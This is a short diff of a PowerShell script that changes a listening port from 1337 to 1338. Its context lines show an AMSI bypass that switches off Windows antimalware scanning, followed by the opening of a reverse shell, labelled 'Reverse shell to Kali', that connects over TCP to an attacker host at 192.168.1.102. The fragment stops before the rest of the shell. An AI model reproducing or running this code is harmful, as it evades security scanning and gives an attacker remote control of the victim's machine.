@@ -4,7 +4,7 @@ GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true);
 
 # Reverse shell to Kali (via TCP)
 $addr = '192.168.1.102'
-$port = 1337
+$port = 1338
 $client = New-Object System.Net.Sockets.TCPClient($addr,$port)
 $stream = $client.GetStream()
 
